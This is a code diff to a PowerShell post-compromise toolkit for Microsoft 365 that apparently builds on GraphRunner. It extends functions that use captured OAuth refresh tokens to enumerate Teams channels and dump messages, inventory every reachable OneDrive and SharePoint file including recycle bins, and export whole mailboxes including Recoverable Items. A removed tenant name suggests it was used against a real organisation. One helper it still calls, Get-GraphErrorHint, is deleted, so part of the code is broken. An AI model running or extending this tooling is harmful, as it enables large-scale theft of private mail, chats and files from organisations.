@@ -73,6 +73,7 @@ function Get-TeamsChannelIds {
                 $response2 = Invoke-RestMethod -Uri "https://login.microsoftonline.com/$($global:tenantid)/oauth2/v2.0/token" -Method Post -ContentType "application/x-www-form-urlencoded;charset=utf-8" -Body $body
             } catch { Write-Host -ForegroundColor Red "[*] Spaces token refresh failed."; continue }
             $refreshtoken = [string]$response2.refresh_token
+            $tokens.refresh_token = $refreshtoken   # refresh tokens rotate on use; keep caller's copy fresh
             $SStoken = $response2.access_token
             $headers3 = @{
                 "Authorization" = "Bearer $SStoken"
@@ -85,14 +86,20 @@ function Get-TeamsChannelIds {
                 $headerN = @{ "Authorization" = "Bearer $SStoken"; "X-Skypetoken" = "$skypeToken"; "User-Agent" = $ua; "Origin" = "https://teams.microsoft.com" }
             } catch { Write-Host -ForegroundColor Red "[*] Authz failed: $($_.Exception.Message)"; continue }
         }
-        try {
-            $chanResponse = Invoke-WebRequest -Uri "https://teams.microsoft.com/api/mt/amer/beta/teams/$($team.id)/channels" -Method GET -Headers $headerN -ErrorAction Stop
-            foreach ($ch in (($chanResponse.Content | ConvertFrom-Json))) {
+        $chanRaw = $null
+        foreach ($region in @('apac', 'amer', 'emea')) {
+            try {
+                $chanRaw = Invoke-RestMethod -Uri "https://teams.microsoft.com/api/mt/$region/beta/teams/$($team.id)/channels" -Headers $headerN -ErrorAction Stop
+                break
+            } catch { }
+        }
+        if ($chanRaw) {
+            foreach ($ch in $chanRaw) {
                 Write-Output ("{0} | {1} | {2}" -f $team.displayName, $ch.displayName, $ch.objectId)
                 $rows += [PSCustomObject]@{ TeamName = $team.displayName; ChannelName = $ch.displayName; ChannelId = $ch.objectId }
             }
-        } catch {
-            Write-Host -ForegroundColor Red "[*] Native enumeration failed for $($team.displayName): $($_.Exception.Message)"
+        } else {
+            Write-Host -ForegroundColor Red "[*] Native enumeration failed for $($team.displayName)."
         }
     }
 
@@ -201,15 +208,12 @@ function Get-TeamsMessages {
             $from = "unknown"
             if ($m.from.user.displayName) { $from = $m.from.user.displayName }
             elseif ($m.from.application.displayName) { $from = $m.from.application.displayName }
-            $content = "$($m.body.content)" -replace "`r`n", " " -replace "`n", " "
+            $content = ("$($m.body.content)" -replace "`r`n", " " -replace "`n", " ") -replace '"', '""'
+            $Container = "$Container" -replace '"', '""'
+            $Channel   = "$Channel" -replace '"', '""'
+            $from      = "$from" -replace '"', '""'
             "$Type,""$Container"",""$Channel"",""$($m.createdDateTime)"",""$from"",""$content""" | Add-Content -Encoding utf8 $OutFile
         }
-    }
-
-    function Sender-Name($m) {
-        if ($m.from.user.displayName) { return $m.from.user.displayName }
-        if ($m.from.application.displayName) { return $m.from.application.displayName }
-        return "unknown"
     }
 
     function Get-Paged {
@@ -327,6 +331,7 @@ function Get-TeamsMessages {
                 try {
                     $r2 = Invoke-RestMethod -Uri "https://login.microsoftonline.com/$($global:tenantid)/oauth2/v2.0/token" -Method Post -ContentType "application/x-www-form-urlencoded;charset=utf-8" -Body $body
                     $refreshToken = [string]$r2.refresh_token
+                    $tokens.refresh_token = $refreshToken   # rotation: keep caller's copy fresh
                     $SStoken = $r2.access_token
                     $h3 = @{
                         "Authorization" = "Bearer $SStoken"
@@ -346,13 +351,16 @@ function Get-TeamsMessages {
                 }
             }
             if ($script:nativeHeaders) {
-                try {
-                    $chanResponse = Invoke-WebRequest -Uri "https://teams.microsoft.com/api/mt/amer/beta/teams/$($team.id)/channels" -Method GET -Headers $script:nativeHeaders -ErrorAction Stop
-                    $nativeRaw = Invoke-RestMethod -Uri "https://teams.microsoft.com/api/mt/amer/beta/teams/$($team.id)/channels" -Headers $script:nativeHeaders
-                    # normalize: native API uses objectId, the rest of the function expects id
-                    $channels = $nativeRaw | ForEach-Object { [PSCustomObject]@{ id = $_.objectId; displayName = $_.displayName } }
-                    Write-Host -ForegroundColor Yellow "[*] Channels retrieved via native Teams API."
-                } catch {
+                foreach ($region in @('apac', 'amer', 'emea')) {
+                    try {
+                        $nativeRaw = Invoke-RestMethod -Uri "https://teams.microsoft.com/api/mt/$region/beta/teams/$($team.id)/channels" -Headers $script:nativeHeaders -ErrorAction Stop
+                        # normalize: native API uses objectId, the rest of the function expects id
+                        $channels = $nativeRaw | ForEach-Object { [PSCustomObject]@{ id = $_.objectId; displayName = $_.displayName } }
+                        Write-Host -ForegroundColor Yellow "[*] Channels retrieved via native Teams API ($region)."
+                        break
+                    } catch { }
+                }
+                if (-not $channels) {
                     Write-Host -ForegroundColor Red "[*] Native channel listing failed for $($team.displayName)."
                 }
             }
@@ -395,7 +403,7 @@ function Get-DriveInventory {
     <#
         .SYNOPSIS
             CSV of EVERY file you can access: your OneDrive, joined groups' libraries,
-            AND every visible SharePoint/OneDrive site (129+) - all in one pass.
+            AND every visible SharePoint/OneDrive site - all in one pass.
             Author: ctrl.cyber
             License: MIT
             Required Dependencies: GraphRunner.ps1 (Get-SharePointSiteURLs, Invoke-RefreshGraphTokens, Get-GraphTokens)
@@ -403,7 +411,11 @@ function Get-DriveInventory {
         .DESCRIPTION
             Coverage: own OneDrive + joined teams' libraries + ALL visible SharePoint sites
             (via Get-SharePointSiteURLs search discovery). Deduplicated by drive ID.
-            Output columns: DriveName, Path, Name, SizeBytes, LastModified, DriveItemId, WebUrl
+            Output columns: DriveName, Path, Name, SizeBytes, LastModified, DriveItemId, WebUrl.
+            LastModified column holds deletedDateTime + deleter for recycle-bin rows; their
+            DriveItemId is prefixed "bin:" (restore uses a different endpoint).
+            Recycle bins are enumerated per resolved SharePoint site AND for the signed-in
+            user's own OneDrive (drive id decoded to composite site id, beta endpoint).
             DriveItemId feeds Invoke-DriveFileDownload.
             Handles 429 (30s backoff), mid-run token refresh, incremental CSV writes.
 
@@ -491,8 +503,6 @@ function Get-DriveInventory {
     "DriveName,Path,Name,SizeBytes,LastModified,DriveItemId,WebUrl" | Out-File -Encoding utf8 $csv
 
     $script:failures = @()
-    $script:nativeHeaders = $null
-    $ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.6045.123 Safari/537.36"
 
     function Test-TokenRefresh {
         if ((Get-Date) - $startTime -ge $refresh_Interval) {
@@ -539,6 +549,7 @@ function Get-DriveInventory {
 
     # ---- discover all drives, deduplicated ----
     $allDrives = [ordered]@{}
+    $resolvedSites = @()   # site ids resolved during discovery (used for recycle-bin phase)
 
     Test-TokenRefresh
 
@@ -564,27 +575,36 @@ function Get-DriveInventory {
 
     # 3. ALL visible SharePoint/OneDrive sites (search discovery, covers non-group sites)
     Write-Host -ForegroundColor Yellow "[*] Discovering all visible sites via search..."
-    $siteUrls = Get-SharePointSiteURLs -Tokens $tokens
-    $host_name = "luxgroupau.sharepoint.com"
-    foreach ($u in $siteUrls) {
-        if ($u -match "^https://([^/]+)/") { $host_name = $Matches[1]; break }
+    $siteUrls = @((Get-SharePointSiteURLs -Tokens $tokens) | ForEach-Object { $_ -replace '^Web URL:\s*', '' })
+    if (-not $siteUrls) {
+        Write-Host -ForegroundColor Red "[*] No site URLs discovered - cannot enumerate SharePoint drives."
+        $script:failures += "[Discovery] no site URLs returned"
     }
 
-    $sitePaths = @{}
+    # pair each host with its own site paths (sites/ and personal/ can live on different hosts)
+    $targets = @{}
     foreach ($u in $siteUrls) {
-        if ($u -match "/(?:sites|personal)/([^/]+?)(/|$)") {
-            $sitePaths[$Matches[1]] = $true
+        $parts = "$u/".Split('/')
+        # "https://host/sites/Name/..." -> [2]=host, [3]=kind, [4]=site name
+        if ($parts[3] -eq 'sites' -or $parts[3] -eq 'personal') {
+            $targets["$($parts[2]):/$($parts[3])/$($parts[4])"] = $true
+        }
+        elseif ($parts[2]) {
+            # no sites/personal segment -> tenant root site
+            $targets["$($parts[2]):/"] = $true
         }
     }
-    Write-Host -ForegroundColor Yellow "[*] $($sitePaths.Keys.Count) unique sites discovered."
+    Write-Host -ForegroundColor Yellow "[*] $($targets.Count) unique sites discovered."
 
     $si = 0
-    foreach ($sitePath in $sitePaths.Keys) {
+    foreach ($target in $targets.Keys) {
         $si++
+        $siteHost, $sitePath = $target -split ':/', 2
         Test-TokenRefresh
 
         try {
-            $site = Invoke-RestMethod -Uri "https://graph.microsoft.com/v1.0/sites/$($host_name):/sites/$sitePath`?`$select=id,displayName,webUrl" -Headers $headers -ErrorAction Stop
+            $site = Invoke-RestMethod -Uri "https://graph.microsoft.com/v1.0/sites/$($siteHost):/$sitePath`?`$select=id,displayName,webUrl" -Headers $headers -ErrorAction Stop
+            $resolvedSites += @{ Id = $site.id; Name = $site.displayName }
         } catch {
             Write-Host -ForegroundColor DarkGray "[$si] site $sitePath not resolvable (denied/removed)"
             $script:failures += "[Denied] site $sitePath"
@@ -614,6 +634,7 @@ function Get-DriveInventory {
 
     # ---- delta walk every unique drive ----
     $totalFiles = 0
+    $deleted = 0
     $di = 0
     foreach ($driveEntry in $allDrives.Values) {
         $di++
@@ -626,6 +647,15 @@ function Get-DriveInventory {
         $count = 0
         foreach ($item in $items) {
             if ($item.folder) { continue }
+            if ($item.'@removed') {
+                $deleted++
+                $path = "$($item.parentReference.path)" -replace ".*/root:", ""
+                $row = '"{0}","{1}","{2}","{3}","{4}","{5}","{6}"' -f `
+                    ($driveName -replace '"', "'"), ($path -replace '"', "'"), `
+                    ("$($item.name)" -replace '"', "'"), "", "", "DELETED", ""
+                Add-Content -Path $csv -Value $row -Encoding utf8
+                continue
+            }
             $count++
             $totalFiles++
             $path = "$($item.parentReference.path)" -replace ".*/root:", ""
@@ -637,7 +667,12 @@ function Get-DriveInventory {
                     $real = Invoke-RestMethod -Uri "https://graph.microsoft.com/v1.0/drives/$($d.id)/root:$enc" -Headers $headers -ErrorAction Stop
                     $item.id = $real.id
                 } catch {
-                    $script:failures += "[NoId] $driveName$path/$($item.name)"
+                    # placeholder without id and path-heal failed (deleted/moved) - record as unresolved
+                    $row = '"{0}","{1}","{2}","{3}","{4}","{5}","{6}"' -f `
+                        ($driveName -replace '"', "'"), ($path -replace '"', "'"), `
+                        ("$($item.name)" -replace '"', "'"), $item.size, `
+                        $item.lastModifiedDateTime, "UNRESOLVED", ""
+                    Add-Content -Path $csv -Value $row -Encoding utf8
                     continue
                 }
             }
@@ -651,7 +686,70 @@ function Get-DriveInventory {
         Start-Sleep -Milliseconds 300
     }
 
-    Write-Host -ForegroundColor Green "`n[*] Done. $totalFiles files across $totalDrives drives -> $csv"
+    # ---- recycle bins (beta): deleted-but-recoverable files per site ----
+    $binItems = 0
+    foreach ($s in $resolvedSites) {
+        Test-TokenRefresh
+        $buri = "https://graph.microsoft.com/beta/sites/$($s.Id)/recycleBin/items?`$top=200"
+        while ($buri) {
+            try {
+                $bin = Invoke-RestMethod -Uri $buri -Headers $headers -ErrorAction Stop
+            } catch {
+                Write-Host -ForegroundColor DarkGray "[*] recycle bin not readable: $($s.Name)"
+                $script:failures += "[RecycleBin] $($s.Name)"
+                break
+            }
+            foreach ($b in $bin.value) {
+                $binItems++
+                $bpath = "$($b.parentReference.path)" -replace ".*/root:", ""
+                $row = '"{0}","{1}","{2}","{3}","{4}","{5}","{6}"' -f `
+                    ("$($s.Name) [RecycleBin]" -replace '"', "'"), ($bpath -replace '"', "'"), `
+                    ("$($b.name)" -replace '"', "'"), $b.size, `
+                    ("$($b.deletedDateTime) by $($b.deletedBy.user.email)" -replace '"', "'"), `
+                    ("bin:" + $b.id), ""
+                Add-Content -Path $csv -Value $row -Encoding utf8
+            }
+            $buri = $bin.'@odata.nextLink'
+        }
+        Start-Sleep -Milliseconds 200
+    }
+
+    # ---- own OneDrive bin: decode drive id -> composite site id ----
+    foreach ($driveEntry in $allDrives.Values) {
+        $d = $driveEntry.Drive
+        if ($d.webUrl -notmatch '/personal/') { continue }
+        try {
+            $b64 = $d.id.Substring(2).Replace('-','+').Replace('_','/')
+            $b64 += ('=' * ((4 - $b64.Length % 4) % 4))
+            $bytes = [Convert]::FromBase64String($b64)
+            $driveHost = ([uri]$d.webUrl).Host
+            $binSiteId = "{0},{1},{2}" -f $driveHost, [Guid]::new([byte[]]$bytes[0..15]), [Guid]::new([byte[]]$bytes[16..31])
+        } catch { continue }
+
+        $buri = "https://graph.microsoft.com/beta/sites/$binSiteId/recycleBin/items?`$top=200"
+        while ($buri) {
+            try { $bin = Invoke-RestMethod -Uri $buri -Headers $headers -ErrorAction Stop }
+            catch {
+                Write-Host -ForegroundColor DarkGray "[*] own OneDrive recycle bin not readable"
+                $script:failures += "[RecycleBin] own OneDrive"
+                break
+            }
+            foreach ($b in $bin.value) {
+                $binItems++
+                $bpath = "$($b.parentReference.path)" -replace ".*/root:", ""
+                $row = '"{0}","{1}","{2}","{3}","{4}","{5}","{6}"' -f `
+                    ("MyOneDrive [RecycleBin]" -replace '"', "'"), ($bpath -replace '"', "'"), `
+                    ("$($b.name)" -replace '"', "'"), $b.size, `
+                    ("$($b.deletedDateTime) by $($b.deletedBy.user.email)" -replace '"', "'"), `
+                    ("bin:" + $b.id), ""
+                Add-Content -Path $csv -Value $row -Encoding utf8
+            }
+            $buri = $bin.'@odata.nextLink'
+        }
+        break   # one personal drive is enough
+    }
+
+    Write-Host -ForegroundColor Green "`n[*] Done. $totalFiles files ($deleted deleted entries recorded), $binItems recycle-bin items, across $($allDrives.Count) drives -> $csv"
     if ($script:failures.Count -gt 0) {
         Write-Host -ForegroundColor Red "[!] $($script:failures.Count) request(s) failed:"
         foreach ($f in $script:failures) { Write-Host -ForegroundColor Red "    $f" }
@@ -696,7 +794,7 @@ function Get-MailboxText {
 
         .PARAMETER Mailbox
 
-            The mailbox UPN to read (e.g. user@luxgroupau.onmicrosoft.com)
+            The mailbox UPN to read (e.g. user@tenant.onmicrosoft.com)
 
         .PARAMETER OutFile
 
@@ -708,7 +806,7 @@ function Get-MailboxText {
 
         .EXAMPLE
 
-            C:\PS> Get-MailboxText -Tokens $tokens -Mailbox user@luxgroupau.onmicrosoft.com
+            C:\PS> Get-MailboxText -Tokens $tokens -Mailbox user@tenant.onmicrosoft.com
     #>
 
     Param(
@@ -782,20 +880,7 @@ function Get-MailboxText {
     $refresh_Interval = [TimeSpan]::FromSeconds($RefreshInterval)
 
     $rows = @()
-
-    function Get-GraphErrorHint {
-        param([int]$StatusCode)
-        switch ($StatusCode) {
-            400 { "bad request — record data possibly malformed" }
-            401 { "token invalid or expired — re-authenticate" }
-            403 { "access denied — insufficient mailbox rights" }
-            404 { "not found — folder/mailbox does not exist" }
-            429 { "throttled — retry in a few seconds" }
-            500 { "server-side error" }
-            503 { "service unavailable — throttled or offline" }
-            default { "HTTP $StatusCode" }
-        }
-    }
+    $script:failures = @()
 
     function Test-TokenRefresh {
         if ((Get-Date) - $startTime -ge $refresh_Interval) {
@@ -837,7 +922,15 @@ function Get-MailboxText {
         }
         $next = $request.'@odata.nextLink'
         while ($next) {
-            $request = Invoke-RestMethod -Method Get -Uri $next -Headers $headers
+            Test-TokenRefresh
+            try {
+                $request = Invoke-RestMethod -Method Get -Uri $next -Headers $headers -ErrorAction Stop
+            } catch {
+                $code = if ($_.Exception.Message -match 'success: (\d+)') { [int]$Matches[1] } else { 0 }
+                Write-Host "  [fail] pagination in '$FolderName': $(Get-GraphErrorHint $code) - folder partially dumped"
+                $script:failures += "[Page] $FolderName"
+                break
+            }
             foreach ($m in $request.value) {
                 $folderRows += [PSCustomObject]@{
                     Folder         = $FolderName
@@ -891,11 +984,9 @@ function Get-MailboxText {
             [PSCustomObject]@{ id = "scheduled"; displayName = "Scheduled" },
             [PSCustomObject]@{ id = "clutter"; displayName = "Clutter" },
             [PSCustomObject]@{ id = "conflicts"; displayName = "Conflicts" },
-            [PSCustomObject]@{ id = "msgfolderroot"; displayName = "Top of Information Store" },
             [PSCustomObject]@{ id = "recoverableitemsdeletions"; displayName = "Recoverable Items - Deletions" },
             [PSCustomObject]@{ id = "recoverableitemsversions"; displayName = "Recoverable Items - Versions" },
-            [PSCustomObject]@{ id = "recoverableitemspurges"; displayName = "Recoverable Items - Purges" },
-            [PSCustomObject]@{ id = "recoverableitemsroot"; displayName = "Recoverable Items - Root" }
+            [PSCustomObject]@{ id = "recoverableitemspurges"; displayName = "Recoverable Items - Purges" }
         )
     }
 
@@ -909,6 +1000,10 @@ function Get-MailboxText {
 
     $rows | Export-Csv $OutFile
     Write-Host "Exported $($rows.Count) plain-text messages from all folders to $OutFile"
+    if ($script:failures.Count -gt 0) {
+        Write-Host -ForegroundColor Red "[!] $($script:failures.Count) folder/page failure(s):"
+        foreach ($f in $script:failures) { Write-Host -ForegroundColor Red "    $f" }
+    }
 }
 
 
